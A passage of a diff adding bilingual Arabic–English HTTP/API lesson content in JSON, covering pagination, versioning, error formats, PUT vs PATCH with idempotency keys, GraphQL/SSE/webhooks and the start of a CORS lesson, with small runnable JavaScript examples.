+      ]
+    },
+    {
+      "id": "http-c10",
+      "part": "api",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ Pagination والـ filtering والـ sorting",
+        "en": "Pagination, filtering and sorting"
+      },
+      "intro": {
+        "ar": "أي list endpoint لازم يبقى فيه pagination من أول يوم، وإلا هيقع لما الداتا تكبر.",
+        "en": "Every list endpoint needs pagination from day one, or it will fall over as data grows."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "Offset مقابل cursor",
+            "en": "Offset vs cursor"
+          },
+          "body": {
+            "ar": [
+              "**Offset/limit** (`?page=3&limit=20`): سهل وبيسمح بالقفز لصفحة معينة. عيوبه: `OFFSET 100000` بطيء لأن الـ DB بتعدّي كل الصفوف دي، ولو اتضاف item جديد وانت بتقلّب هتشوف تكرار أو هتفوّت items.",
+              "**Cursor (keyset)** (`?after=eyJpZCI6OTgxfQ&limit=20`): بتقول \"هات اللي بعد آخر واحد شفته\" (`WHERE id < 981 ORDER BY id DESC`). سريع مع index ومستقر مع الإضافات. عيبه: مفيش \"روح لصفحة 50\".",
+              "الـ feeds والـ infinite scroll → cursor. الـ admin tables الصغيرة → offset مقبول."
+            ],
+            "en": [
+              "**Offset/limit** (`?page=3&limit=20`): simple and allows jumping to a page. Downsides: `OFFSET 100000` is slow because the DB walks all those rows, and new items inserted while paging cause duplicates or skipped items.",
+              "**Cursor (keyset)** (`?after=eyJpZCI6OTgxfQ&limit=20`): \"give me what comes after the last one I saw\" (`WHERE id < 981 ORDER BY id DESC`). Fast with an index and stable under inserts. Downside: no \"jump to page 50\".",
+              "Feeds and infinite scroll → cursor. Small admin tables → offset is fine."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const posts = Array.from({ length: 7 }, (_, i) => ({ id: 7 - i }));  // newest first\nconst encode = obj => btoa(JSON.stringify(obj));\nconst decode = c => JSON.parse(atob(c));\n\nfunction list(cursor, limit = 3) {\n  const after = cursor ? decode(cursor).id : Infinity;\n  const page = posts.filter(p => p.id < after).slice(0, limit);\n  const last = page[page.length - 1];\n  const hasMore = !!last && posts.some(p => p.id < last.id);\n  return { data: page.map(p => p.id), nextCursor: hasMore ? encode({ id: last.id }) : null };\n}\nlet r = list();\nconsole.log(r.data, r.nextCursor);   // [ 7, 6, 5 ] eyJpZCI6NX0=\nposts.unshift({ id: 8 });            // a new post arrives while paging\nr = list(r.nextCursor);\nconsole.log(r.data);                 // [ 4, 3, 2 ]  (no duplicate of 5)\nconsole.log(list(r.nextCursor));     // { data: [ 1 ], nextCursor: null }",
+            "try": {
+              "ar": "اعمل نفس السيناريو بـ offset (slice(3, 6)) بعد الـ unshift وشوف الـ 5 بتتكرر.",
+              "en": "Repeat with offset (slice(3, 6)) after the unshift and see 5 repeated."
+            }
+          },
+          "tip": {
+            "ar": "خلي الـ cursor opaque (base64) عشان تقدر تغير شكله جوه من غير ما تكسر الـ clients.",
+            "en": "Keep the cursor opaque (base64) so you can change its contents without breaking clients."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Filtering والـ sorting",
+            "en": "Filtering and sorting"
+          },
+          "body": {
+            "ar": [
+              "- Filters في الـ query: `?status=paid&created_after=2026-01-01`، أو أقواس للعمليات: `?price[gte]=100&price[lte]=500`.",
+              "- Sorting: `?sort=-created_at,name` (الـ `-` يعني تنازلي).",
+              "- Sparse fields: `?fields=id,total`.",
+              "- **Whitelist** للحقول المسموح بيها في الـ sort والـ filter؛ متحطش اسم العمود اللي جاي من اليوزر في الـ SQL مباشرة (SQL injection، وكمان أعمدة من غير index).",
+              "- حط حد أقصى للـ `limit` (مثلاً 100)."
+            ],
+            "en": [
+              "- Filters in the query: `?status=paid&created_after=2026-01-01`, or brackets for operators: `?price[gte]=100&price[lte]=500`.",
+              "- Sorting: `?sort=-created_at,name` (`-` means descending).",
+              "- Sparse fields: `?fields=id,total`.",
+              "- **Whitelist** sortable/filterable fields; never put a user-supplied column name straight into SQL (SQL injection, plus unindexed columns).",
+              "- Cap `limit` (e.g. 100)."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const SORTABLE = new Set(['created_at', 'total', 'name']);\nfunction parseListQuery(search) {\n  const q = new URLSearchParams(search);\n  const limit = Math.min(Number(q.get('limit')) || 20, 100);\n  const sort = (q.get('sort') || '-created_at').split(',')\n    .map(f => ({ field: f.replace(/^-/, ''), dir: f.startsWith('-') ? 'desc' : 'asc' }))\n    .filter(s => SORTABLE.has(s.field));\n  const filters = {};\n  for (const [k, v] of q) {\n    const m = k.match(/^(\\w+)\\[(gte|lte)\\]$/);\n    if (m) filters[m[1]] = { ...filters[m[1]], [m[2]]: Number(v) };\n  }\n  return { limit, sort, filters };\n}\nconsole.log(JSON.stringify(parseListQuery('?limit=500&sort=-total,password&price[gte]=100&price[lte]=500')));\n// {\"limit\":100,\"sort\":[{\"field\":\"total\",\"dir\":\"desc\"}],\"filters\":{\"price\":{\"gte\":100,\"lte\":500}}}",
+            "try": {
+              "ar": "جرّب sort=name من غير \"-\".",
+              "en": "Try sort=name without \"-\"."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "شكل الـ response",
+            "en": "The response shape"
+          },
+          "body": {
+            "ar": [
+              "رجّع الداتا والـ metadata مع بعض، أو استخدم `Link` header (زي GitHub). المهم الثبات في كل الـ endpoints.",
+              "الـ `total` count ممكن يبقى مكلف جداً على جداول كبيرة (`COUNT(*)`)؛ في الـ cursor pagination غالباً بنكتفي بـ `hasMore`."
+            ],
+            "en": [
+              "Return data and metadata together, or use a `Link` header (like GitHub). Consistency across endpoints is what matters.",
+              "A `total` count can be very expensive on large tables (`COUNT(*)`); with cursor pagination we usually return only `hasMore`."
+            ]
+          },
+          "example": {
+            "lang": "json",
+            "runnable": false,
+            "code": "{\n  \"data\": [ { \"id\": 7, \"title\": \"Hello\" }, { \"id\": 6, \"title\": \"HTTP/3\" } ],\n  \"page\": { \"limit\": 2, \"nextCursor\": \"eyJpZCI6Nn0=\", \"hasMore\": true }\n}"
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Offset سهل بس بطيء وغير مستقر مع الإضافات",
+          "Cursor (keyset) سريع ومستقر، ومثالي للـ feeds",
+          "Whitelist لحقول الـ sort والـ filter",
+          "حط max للـ limit وخلي الـ cursor opaque"
+        ],
+        "en": [
+          "Offset is simple but slow and unstable under inserts",
+          "Cursor (keyset) is fast and stable, ideal for feeds",
+          "Whitelist sort and filter fields",
+          "Cap the limit and keep cursors opaque"
+        ]
+      },
+      "related": [
+        "http-l12"
+      ]
+    },
+    {
+      "id": "http-c11",
+      "part": "api",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ Versioning وشكل الأخطاء",
+        "en": "Versioning and error format"
+      },
+      "intro": {
+        "ar": "الـ API عقد مع الـ clients (موبايل مش بيتحدّث فوراً مثلاً). لازم تعرف تطوّر من غير ما تكسر، وترجع أخطاء مفهومة.",
+        "en": "An API is a contract with clients (mobile apps do not update instantly). You must evolve it without breaking them and return understandable errors."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "إمتى تحتاج version جديد؟",
+            "en": "When do you need a new version?"
+          },
+          "body": {
+            "ar": [
+              "**Non-breaking** (مش محتاج version): إضافة field جديد، endpoint جديد، parameter اختياري.",
+              "**Breaking**: شيل أو rename لـ field، تغيير نوعه، تغيير معنى status code، جعل parameter إجباري.",
+              "الـ clients لازم تتجاهل الـ fields اللي متعرفهاش (**tolerant reader**) عشان الإضافات تبقى آمنة."
+            ],
+            "en": [
+              "**Non-breaking** (no new version): adding a field, a new endpoint, an optional parameter.",
+              "**Breaking**: removing or renaming a field, changing its type, changing a status code meaning, making a parameter required.",
+              "Clients must ignore unknown fields (**tolerant reader**) so additions stay safe."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "طرق الـ versioning",
+            "en": "Versioning strategies"
+          },
+          "body": {
+            "ar": [
+              "- **في الـ URL**: `/v1/orders` — الأوضح والأسهل في الـ caching والـ debugging، والأشهر.",
+              "- **Header**: `Accept: application/vnd.shop.v2+json` أو `Api-Version: 2026-01-15` (زي Stripe بالتاريخ).",
+              "- **Query**: `?version=2` — سهل بس بيتلخبط مع الـ caching.",
+              "أياً كان: ادعم القديم فترة واعلن عن الإلغاء بـ `Deprecation` و `Sunset` headers."
+            ],
+            "en": [
+              "- **In the URL**: `/v1/orders` — the clearest, easiest to cache and debug, and most common.",
+              "- **Header**: `Accept: application/vnd.shop.v2+json` or `Api-Version: 2026-01-15` (Stripe-style dates).",
+              "- **Query**: `?version=2` — easy but messier for caching.",
+              "Whatever you choose: support the old version for a while and announce removal with `Deprecation` and `Sunset` headers."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "HTTP/1.1 200 OK\nContent-Type: application/json\nDeprecation: @1767225600\nSunset: Wed, 30 Jun 2027 23:59:59 GMT\nLink: </v2/orders>; rel=\"successor-version\""
+          }
+        },
+        {
+          "heading": {
+            "ar": "Problem Details (application/problem+json)",
+            "en": "Problem Details (application/problem+json)"
+          },
+          "body": {
+            "ar": [
+              "بدل ما كل endpoint يرجع الأخطاء بشكل مختلف، فيه standard هو **RFC 9457** (Problem Details): `Content-Type: application/problem+json` وفيه:",
+              "- `type`: URI بيعرّف نوع المشكلة. `title`: وصف قصير ثابت. `status`: نفس الـ HTTP status.",
+              "- `detail`: شرح للحالة دي بالذات. `instance`: الـ request أو الـ resource.",
+              "- وتقدر تضيف fields بتاعتك زي `errors` للـ validation أو `traceId`.",
+              "متطلعش stack traces أو رسايل SQL لليوزر؛ سجّلها عندك وابعت `traceId`."
+            ],
+            "en": [
+              "Instead of every endpoint inventing its own error shape, use **RFC 9457** (Problem Details): `Content-Type: application/problem+json` with:",
+              "- `type`: a URI identifying the problem type. `title`: a short fixed summary. `status`: the HTTP status.",
+              "- `detail`: an explanation of this occurrence. `instance`: the request or resource.",
+              "- Add your own fields such as `errors` for validation or `traceId`.",
+              "Never leak stack traces or SQL messages; log them and return a `traceId`."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function problem(status, type, title, extra = {}) {\n  return new Response(JSON.stringify({ type, title, status, ...extra }), {\n    status,\n    headers: { 'Content-Type': 'application/problem+json' },\n  });\n}\nconst res = problem(422, 'https://api.shop.example/problems/validation', 'Validation failed', {\n  detail: 'Two fields are invalid.',\n  errors: [\n    { field: 'email', message: 'must be a valid email' },\n    { field: 'quantity', message: 'must be >= 1' },\n  ],\n  traceId: 'req_8f2c',\n});\nconsole.log(res.status, res.headers.get('content-type')); // 422 application/problem+json\nconst body = await res.json();\nconsole.log(body.title, '-', body.errors.map(e => e.field).join(', ')); // Validation failed - email, quantity",
+            "try": {
+              "ar": "اعمل problem لـ 409 لما الـ email مستخدم.",
+              "en": "Create a 409 problem for an email that is already taken."
+            }
+          },
+          "tip": {
+            "ar": "الـ `title` ثابت لنوع المشكلة، والـ `detail` هو اللي بيتغير — الـ client يعتمد على `type` مش على النص.",
+            "en": "`title` is fixed per problem type and `detail` varies — clients should rely on `type`, not on text."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الإضافة مش breaking، الحذف والتغيير breaking",
+          "URL versioning (/v1) الأشهر والأوضح",
+          "Deprecation و Sunset للإعلان عن الإلغاء",
+          "الأخطاء بـ application/problem+json (RFC 9457)",
+          "متسرّبش stack traces؛ ابعت traceId"
+        ],
+        "en": [
+          "Adding is non-breaking; removing/changing is breaking",
+          "URL versioning (/v1) is the most common and clear",
+          "Deprecation and Sunset headers announce removal",
+          "Errors as application/problem+json (RFC 9457)",
+          "Do not leak stack traces; return a traceId"
+        ]
+      },
+      "related": [
+        "http-l11",
+        "http-l14"
+      ]
+    },
+    {
+      "id": "http-c12",
+      "part": "api",
+      "level": "intermediate",
+      "title": {
+        "ar": "PUT مقابل PATCH والـ Idempotency keys",
+        "en": "PUT vs PATCH and idempotency keys"
+      },
+      "intro": {
+        "ar": "التحديث الجزئي والـ retries الآمنة من أكتر الحاجات اللي بتفرّق API محترم عن API بيعمل double charge.",
+        "en": "Partial updates and safe retries are what separate a solid API from one that double-charges customers."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "PUT مقابل PATCH",
+            "en": "PUT vs PATCH"
+          },
+          "body": {
+            "ar": [
+              "- `PUT /users/7` = **استبدال كامل**: الـ body هو الـ resource الجديد كله. أي field مش مبعوت يتشال أو يرجع للـ default. idempotent.",
+              "- `PATCH /users/7` = **تعديل جزئي**: ابعت اللي اتغير بس.",
+              "أشهر format للـ PATCH هو **JSON Merge Patch** (`application/merge-patch+json`): الـ object بيتدمج، و `null` معناها امسح الـ field. فيه كمان **JSON Patch** (`application/json-patch+json`) اللي هو list عمليات `add/remove/replace`."
+            ],
+            "en": [
+              "- `PUT /users/7` = **full replacement**: the body is the entire new resource. Missing fields are removed or reset. Idempotent.",
+              "- `PATCH /users/7` = **partial update**: send only what changed.",
+              "The most common PATCH format is **JSON Merge Patch** (`application/merge-patch+json`): objects are merged and `null` deletes a field. There is also **JSON Patch** (`application/json-patch+json`), a list of `add/remove/replace` operations."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function mergePatch(target, patch) {\n  if (patch === null || typeof patch !== 'object' || Array.isArray(patch)) return patch;\n  const out = (target && typeof target === 'object' && !Array.isArray(target)) ? { ...target } : {};\n  for (const [k, v] of Object.entries(patch)) {\n    if (v === null) delete out[k];\n    else out[k] = mergePatch(out[k], v);\n  }\n  return out;\n}\nconst user = { name: 'Mona', phone: '0100', address: { city: 'Cairo', street: 'Tahrir' } };\n\n// PUT: the body replaces everything\nconst put = { name: 'Mona A.' };\nconsole.log(put);                     // { name: 'Mona A.' }  (phone and address are gone)\n\n// PATCH (merge patch): only what changed\nconsole.log(mergePatch(user, { name: 'Mona A.', phone: null, address: { city: 'Giza' } }));\n// { name: 'Mona A.', address: { city: 'Giza', street: 'Tahrir' } }",
+            "try": {
+              "ar": "ابعت tags: [\"a\"] في الـ patch وشوف إن الـ arrays بتتستبدل كلها.",
+              "en": "Send tags: [\"a\"] in the patch and notice arrays are replaced whole."
+            }
+          },
+          "tip": {
+            "ar": "PATCH ممكن يبقى idempotent (merge patch غالباً كده) بس مش مضمون؛ مثلاً `{\"op\":\"increment\"}` مش idempotent.",
+            "en": "PATCH can be idempotent (merge patch usually is) but it is not guaranteed; e.g. an `increment` operation is not."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Idempotency keys",
+            "en": "Idempotency keys"
+          },
+          "body": {
+            "ar": [
+              "المشكلة: الـ client بعت `POST /payments`، والـ network وقعت قبل الرد. هل الدفع حصل؟ لو عمل retry ممكن يدفع مرتين.",
+              "الحل (زي Stripe): الـ client يولّد UUID ويبعته في `Idempotency-Key`. السيرفر يخزّن `key → response` (مع hash للـ body):",
+              "- نفس الـ key ونفس الـ body → رجّع الـ response المتخزن من غير ما تنفذ تاني.",
+              "- نفس الـ key بـ body مختلف → `422` أو `409`.",
+              "- لو الطلب الأول لسه شغال → `409 Conflict` (أو استنى). والـ keys بتنتهي بعد 24 ساعة مثلاً."
+            ],
+            "en": [
+              "The problem: the client sent `POST /payments` and the network dropped before the reply. Did the payment happen? A blind retry may charge twice.",
+              "The fix (Stripe-style): the client generates a UUID and sends it as `Idempotency-Key`. The server stores `key → response` (plus a body hash):",
+              "- Same key, same body → return the stored response without executing again.",
+              "- Same key, different body → `422` or `409`.",
+              "- First request still in progress → `409 Conflict` (or wait). Keys expire, e.g. after 24 hours."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const store = new Map();\nlet charges = 0;\nfunction createPayment(key, body) {\n  const fp = JSON.stringify(body);\n  const saved = store.get(key);\n  if (saved) {\n    if (saved.fp !== fp) return { status: 422, error: 'key reused with a different body' };\n    return { ...saved.res, replayed: true };\n  }\n  charges++;                                   // the real side effect\n  const res = { status: 201, id: 'pay_' + charges };\n  store.set(key, { fp, res });\n  return res;\n}\nconst key = crypto.randomUUID();\nconsole.log(createPayment(key, { amount: 500 })); // { status: 201, id: 'pay_1' }\nconsole.log(createPayment(key, { amount: 500 })); // { status: 201, id: 'pay_1', replayed: true }\nconsole.log(createPayment(key, { amount: 900 })); // { status: 422, error: 'key reused with a different body' }\nconsole.log('charges:', charges);                 // charges: 1",
+            "try": {
+              "ar": "جرّب key جديد لنفس الـ body.",
+              "en": "Try a new key with the same body."
+            }
+          },
+          "tip": {
+            "ar": "في السيرفر الحقيقي خزّن الـ key في نفس الـ DB transaction مع العملية (أو unique constraint) عشان الـ race conditions.",
+            "en": "In a real server store the key in the same DB transaction as the operation (or behind a unique constraint) to handle races."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Optimistic concurrency",
+            "en": "Optimistic concurrency"
+          },
+          "body": {
+            "ar": [
+              "لو اتنين عدّلوا نفس الـ resource في نفس الوقت، الأخير بيمسح شغل الأول (**lost update**). الحل: الـ client يبعت `If-Match: \"<etag>\"` مع الـ PUT/PATCH.",
+              "لو الـ ETag الحالي على السيرفر اتغير، السيرفر يرد `412 Precondition Failed` والـ client يجيب النسخة الجديدة ويعيد."
+            ],
+            "en": [
+              "When two people edit the same resource concurrently, the last write silently wipes the first (**lost update**). Fix: the client sends `If-Match: \"<etag>\"` with the PUT/PATCH.",
+              "If the server’s current ETag has changed, it replies `412 Precondition Failed` and the client refetches and retries."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "PATCH /docs/42 HTTP/1.1\nIf-Match: \"v7\"\nContent-Type: application/merge-patch+json\n\n{\"title\":\"New title\"}\n\nHTTP/1.1 412 Precondition Failed\nETag: \"v8\""
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "PUT = استبدال كامل و idempotent، PATCH = تعديل جزئي",
+          "Merge patch: null بتمسح، والـ arrays بتتستبدل",
+          "Idempotency-Key بيخلي الـ POST retry آمن",
+          "If-Match + 412 بيمنع الـ lost updates"
+        ],
+        "en": [
+          "PUT = full replace and idempotent; PATCH = partial",
+          "Merge patch: null deletes, arrays are replaced",
+          "An Idempotency-Key makes POST retries safe",
+          "If-Match + 412 prevents lost updates"
+        ]
+      },
+      "related": [
+        "http-l13",
+        "http-l04"
+      ]
+    },
+    {
+      "id": "http-c13",
+      "part": "api",
+      "level": "advanced",
+      "title": {
+        "ar": "GraphQL و WebSockets و SSE و Webhooks",
+        "en": "GraphQL, WebSockets, SSE and webhooks"
+      },
+      "intro": {
+        "ar": "REST مش الحل الوحيد. السؤال المعتاد: \"إمتى تستخدم كل واحد؟\" — والإجابة دايماً بالـ trade-offs.",
+        "en": "REST is not the only option. The usual question is \"when would you use each?\" — and the answer is always about trade-offs."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "GraphQL",
+            "en": "GraphQL"
+          },
+          "body": {
+            "ar": [
+              "endpoint واحد (`POST /graphql`) والـ client بيطلب **الحقول اللي محتاجها بالظبط**. بيحل الـ over-fetching والـ under-fetching، وكويس لما عندك clients كتير بشاشات مختلفة.",
+              "التكاليف: الـ HTTP caching أصعب (كله POST لنفس الـ URL)، مشكلة **N+1** في الـ resolvers (الحل DataLoader)، ولازم تحمي نفسك من الـ queries التقيلة (depth/complexity limits، persisted queries). والأخطاء غالباً بترجع `200` مع `errors`."
+            ],
+            "en": [
+              "One endpoint (`POST /graphql`), and the client asks for **exactly the fields it needs**. It solves over- and under-fetching and suits many clients with different screens.",
+              "Costs: HTTP caching is harder (everything is a POST to one URL), **N+1** in resolvers (fix with DataLoader), and you must guard against expensive queries (depth/complexity limits, persisted queries). Errors often come back as `200` with an `errors` array."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "POST /graphql\n{ \"query\": \"query { user(id: 7) { name orders(last: 2) { id total } } }\" }\n\n200 OK\n{ \"data\": { \"user\": { \"name\": \"Mona\", \"orders\": [ { \"id\": 981, \"total\": 450 }, { \"id\": 975, \"total\": 120 } ] } } }"
+          }
+        },
+        {
+          "heading": {
+            "ar": "WebSockets و SSE",
+            "en": "WebSockets and SSE"
+          },
+          "body": {
+            "ar": [
+              "**WebSocket**: بيبدأ HTTP request فيه `Upgrade: websocket` والسيرفر يرد `101 Switching Protocols`، وبعدها connection **ثنائي الاتجاه** دايم. مناسب للـ chat والألعاب والـ collaboration. محتاج sticky sessions أو pub/sub (Redis) لما تعمل scale.",
+              "**SSE (Server-Sent Events)**: response عادي `Content-Type: text/event-stream` مفتوح، والسيرفر يبعت events **في اتجاه واحد**. فيه reconnect تلقائي و `Last-Event-ID`. ممتاز للـ notifications والـ live dashboards وبث ردود الـ AI token بـ token.",
+              "لو الـ client محتاج يبعت بس أحياناً → SSE + POST عادي أبسط من WebSocket."
+            ],
+            "en": [
+              "**WebSocket**: starts as an HTTP request with `Upgrade: websocket`; the server replies `101 Switching Protocols`, then a persistent **bidirectional** connection. Good for chat, games and collaboration. Needs sticky sessions or pub/sub (Redis) to scale.",
+              "**SSE (Server-Sent Events)**: a normal response with `Content-Type: text/event-stream` kept open; the server pushes events **one way**. Built-in reconnect and `Last-Event-ID`. Great for notifications, live dashboards and streaming AI replies token by token.",
+              "If the client only occasionally sends data → SSE + plain POST is simpler than WebSocket."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Parse an SSE stream chunk (the text/event-stream wire format)\nconst chunk = 'id: 41\\nevent: price\\ndata: {\"symbol\":\"EGX30\",\"value\":31250}\\n\\n' +\n              'id: 42\\ndata: plain message\\n\\n';\nfunction parseSSE(text) {\n  return text.split('\\n\\n').filter(Boolean).map(block => {\n    const ev = { event: 'message', data: '' };\n    for (const line of block.split('\\n')) {\n      const i = line.indexOf(':');\n      const field = line.slice(0, i), value = line.slice(i + 1).trimStart();\n      if (field === 'data') ev.data += (ev.data ? '\\n' : '') + value;\n      else if (field === 'event' || field === 'id') ev[field] = value;\n    }\n    return ev;\n  });\n}\nconsole.log(parseSSE(chunk));\n// [ { event: 'price', data: '{\"symbol\":\"EGX30\",\"value\":31250}', id: '41' },\n//   { event: 'message', data: 'plain message', id: '42' } ]",
+            "try": {
+              "ar": "ضيف سطرين data في نفس الـ event وشوف بيتجمعوا بـ newline.",
+              "en": "Add two data lines in one event and see them joined by a newline."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "Webhooks وجدول الاختيار",
+            "en": "Webhooks and a decision table"
+          },
+          "body": {
+            "ar": [
+              "**Webhook** = السيرفر بتاعهم بيعمل `POST` على URL عندك لما حاجة تحصل (دفع نجح في Stripe، push في GitHub). ده server-to-server.",
+              "- **تحقق من التوقيع**: HMAC للـ body بـ secret مشترك (`Stripe-Signature`) + timestamp عشان الـ replay.",
+              "- رد بسرعة بـ `2xx` واعمل الشغل في queue، لأنهم بيعملوا retry لو اتأخرت.",
+              "- الـ events ممكن توصل **مكررة أو مش بالترتيب** → خلي الـ handler idempotent (خزّن الـ event id).",
+              "الخلاصة: CRUD عام → REST. شاشات كتير بحقول مختلفة → GraphQL. push من السيرفر بس → SSE. ثنائي real-time → WebSocket. إشعار سيرفر لسيرفر → Webhook."
+            ],
+            "en": [
+              "A **webhook** = their server `POST`s to your URL when something happens (payment succeeded in Stripe, a push on GitHub). It is server-to-server.",
+              "- **Verify the signature**: an HMAC of the body with a shared secret (`Stripe-Signature`) + a timestamp against replays.",
+              "- Reply fast with `2xx` and do the work in a queue, because they retry if you are slow.",
+              "- Events may arrive **duplicated or out of order** → make the handler idempotent (store the event id).",
+              "Summary: general CRUD → REST. Many screens with different fields → GraphQL. Server push only → SSE. Bidirectional real-time → WebSocket. Server-to-server notification → webhook."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Verify a webhook signature with HMAC-SHA256 (Web Crypto)\nconst enc = new TextEncoder();\nasync function sign(secret, payload) {\n  const key = await crypto.subtle.importKey('raw', enc.encode(secret), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);\n  const sig = await crypto.subtle.sign('HMAC', key, enc.encode(payload));\n  return [...new Uint8Array(sig)].map(b => b.toString(16).padStart(2, '0')).join('');\n}\nconst secret = 'whsec_demo';\nconst body = '{\"id\":\"evt_1\",\"type\":\"payment.succeeded\"}';\nconst timestamp = 1767225600;\nconst header = await sign(secret, timestamp + '.' + body);   // what the provider sends\n\nasync function verify(body, ts, sig, now) {\n  if (Math.abs(now - ts) > 300) return false;                  // too old: replay\n  return (await sign(secret, ts + '.' + body)) === sig;        // use a constant-time compare in production\n}\nconsole.log(await verify(body, timestamp, header, timestamp + 10));                 // true\nconsole.log(await verify(body.replace('succeeded', 'failed'), timestamp, header, timestamp + 10)); // false\nconsole.log(await verify(body, timestamp, header, timestamp + 3600));               // false",
+            "try": {
+              "ar": "غيّر الـ secret في verify وشوف النتيجة.",
+              "en": "Change the secret inside verify and see the result."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "GraphQL: الـ client يختار الحقول، بس الـ caching و N+1 أصعب",
+          "WebSocket: ثنائي الاتجاه بعد 101 Switching Protocols",
+          "SSE: push في اتجاه واحد فوق HTTP مع reconnect تلقائي",
+          "Webhooks: تحقق من HMAC، رد بسرعة، وخلي الـ handler idempotent"
+        ],
+        "en": [
+          "GraphQL: clients choose fields, but caching and N+1 get harder",
+          "WebSocket: bidirectional after 101 Switching Protocols",
+          "SSE: one-way push over HTTP with auto-reconnect",
+          "Webhooks: verify the HMAC, reply fast, make handlers idempotent"
+        ]
+      },
+      "related": [
+        "http-l15",
+        "http-l16"
+      ]
+    },
+    {
+      "id": "http-c14",
+      "part": "security",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ Same-Origin Policy والـ CORS",
+        "en": "Same-origin policy and CORS"
+      },
+      "intro": {
+        "ar": "\"CORS error\" أشهر error بيقابل أي frontend developer. لما تفهم إن الـ browser هو اللي بيمنع مش السيرفر، هتحلها في دقيقة.",
+        "en": "The \"CORS error\" is the most famous frontend error. Once you understand that the browser, not the server, is blocking you, you will fix it in a minute."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ Same-Origin Policy",
+            "en": "The same-origin policy"
+          },
+          "body": {
+            "ar": [
+              "الـ **SOP** بتمنع JavaScript من صفحة على origin معين إنها **تقرا** responses من origin تاني. من غيرها أي موقع تفتحه كان يقدر يعمل `fetch` لـ `bank.com` بالـ cookies بتاعتك ويقرا رصيدك.",
+              "خلي بالك من التفاصيل:",
+              "- الـ SOP بتمنع **القراية**، مش الإرسال. الـ request ممكن يوصل للسيرفر ويتنفذ (وده اللي الـ CSRF بيستغله).",
+              "- الـ `<img>` و `<script src>` و `<link>` و الـ form submit مسموحين cross-origin من زمان (embedding).",
+              "- الـ CORS **مش حماية**؛ هو طريقة السيرفر يقول بيها \"اسمح للـ origin ده يقرا\". هو **تخفيف** للـ SOP."
+            ],
+            "en": [
+              "The **SOP** prevents JavaScript on one origin from **reading** responses from another origin. Without it, any site you open could `fetch` `bank.com` with your cookies and read your balance.",
+              "Mind the details:",
+              "- SOP blocks **reading**, not sending. The request may reach the server and execute (this is what CSRF exploits).",
+              "- `<img>`, `<script src>`, `<link>` and form submissions have always been allowed cross-origin (embedding).",
+              "- CORS is **not a protection**; it is how a server says \"let this origin read me\". It **relaxes** the SOP."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "Simple requests مقابل preflight",
+            "en": "Simple requests vs preflight"
+          },
+          "body": {
+            "ar": [
+              "**Simple request**: method `GET` أو `HEAD` أو `POST`، و headers عادية بس، و `Content-Type` واحد من `text/plain` أو `application/x-www-form-urlencoded` أو `multipart/form-data`. الـ browser يبعته على طول ومعاه `Origin`، ويبص على `Access-Control-Allow-Origin` في الرد.",
+              "**Preflight**: أي حاجة غير كده (`PUT`/`DELETE`/`PATCH`، `Content-Type: application/json`، header زي `Authorization`). الـ browser يبعت الأول `OPTIONS` فيه `Access-Control-Request-Method` و `Access-Control-Request-Headers`، ولو السيرفر وافق يبعت الـ request الحقيقي.",
+              "`Access-Control-Max-Age` بيخلي الـ browser يعمل cache للـ preflight فميتكررش مع كل request."
+            ],
+            "en": [
+              "A **simple request**: method `GET`, `HEAD` or `POST`, only basic headers, and a `Content-Type` of `text/plain`, `application/x-www-form-urlencoded` or `multipart/form-data`. The browser sends it immediately with `Origin` and checks `Access-Control-Allow-Origin` on the reply.",
+              "A **preflight**: anything else (`PUT`/`DELETE`/`PATCH`, `Content-Type: application/json`, a header such as `Authorization`). The browser first sends `OPTIONS` with `Access-Control-Request-Method` and `Access-Control-Request-Headers`; if the server agrees, it sends the real request.",
+              "`Access-Control-Max-Age` lets the browser cache the preflight so it is not repeated on every request."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "OPTIONS /api/orders HTTP/1.1\nOrigin: https://app.example.com\nAccess-Control-Request-Method: PATCH\nAccess-Control-Request-Headers: authorization, content-type\n\nHTTP/1.1 204 No Content\nAccess-Control-Allow-Origin: https://app.example.com\nAccess-Control-Allow-Methods: GET, POST, PATCH, DELETE\nAccess-Control-Allow-Headers: authorization, content-type\nAccess-Control-Allow-Credentials: true\nAccess-Control-Max-Age: 600\nVary: Origin"
+          },
+          "tip": {
+            "ar": "الـ curl و Postman مبيعملوش CORS خالص — لو شغال في Postman ومش شغال في الـ browser يبقى CORS.",
+            "en": "curl and Postman do not enforce CORS — if it works in Postman but not in the browser, it is CORS."
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ credentials ودالة القرار",
+            "en": "Credentials and the decision function"
+          },
+          "body": {
+            "ar": [
